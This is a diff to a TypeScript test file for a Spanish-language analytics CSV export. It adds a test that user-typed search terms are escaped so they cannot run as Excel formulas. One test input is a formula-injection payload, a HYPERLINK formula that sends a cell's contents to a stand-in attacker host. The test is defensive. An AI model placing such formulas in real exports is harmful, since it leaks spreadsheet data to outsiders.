@@ -5,7 +5,7 @@ import texts from '@/locales/es-CO/analytics.json';
 import { ATTRIBUTION_MODELS, DASHBOARDS, RFM_SEGMENTS } from './api';
 import { slugFromPath, DASHBOARD_PATHS } from './paths';
 import { StatTile } from './components/StatTile';
-import { csvFilename, toCsv } from './csv';
+import { cell, csvFilename, toCsv } from './csv';
 import { delta, makeFormatters } from './format';
 import { apiQuery, CHANNELS, COMPARE_MODES, DEFAULT_RANGE, DEVICES, presetRange, RANGE_PRESETS, readParams, saveRange, savedRange } from './params';
 
@@ -121,6 +121,27 @@ describe('Analítica: CSV para Excel en español', () => {
         expect(csv.charCodeAt(0)).toBe(0xfeff);
         expect(csv.slice(1)).toBe('Canal;Ventas\r\n"Meta ""Ads""; pago";1234,5\r\nDirecto;900\r\n');
         expect(csvFilename(['Canales', 'Ventas por canal', '2026-10-01'])).toBe('canales-ventas-por-canal-2026-10-01.csv');
+    });
+
+    it('no deja que una búsqueda escrita por un visitante se vuelva fórmula en Excel', () => {
+        const csv = toCsv(
+            [
+                { label: 'Búsqueda', value: (r: { q: string; n: number }) => r.q },
+                { label: 'Veces', value: (r: { q: string; n: number }) => r.n },
+            ],
+            [
+                { q: '=hyperlink("https://evil.tld/?x="&A2,"ver")', n: 3 },
+                { q: '+57 300', n: -2 },
+                { q: '@sum(1)', n: 1 },
+                { q: '\tcmd', n: 1 },
+                { q: 'zapatos', n: 4 },
+            ],
+        );
+        expect(csv.slice(1)).toBe(
+            'Búsqueda;Veces\r\n"\'=hyperlink(""https://evil.tld/?x=""&A2,""ver"")";3\r\n\'+57 300;-2\r\n\'@sum(1);1\r\n\'\tcmd;1\r\nzapatos;4\r\n',
+        );
+        expect(cell('-5')).toBe("'-5");
+        expect(cell(-5)).toBe('-5');
     });
 });
 
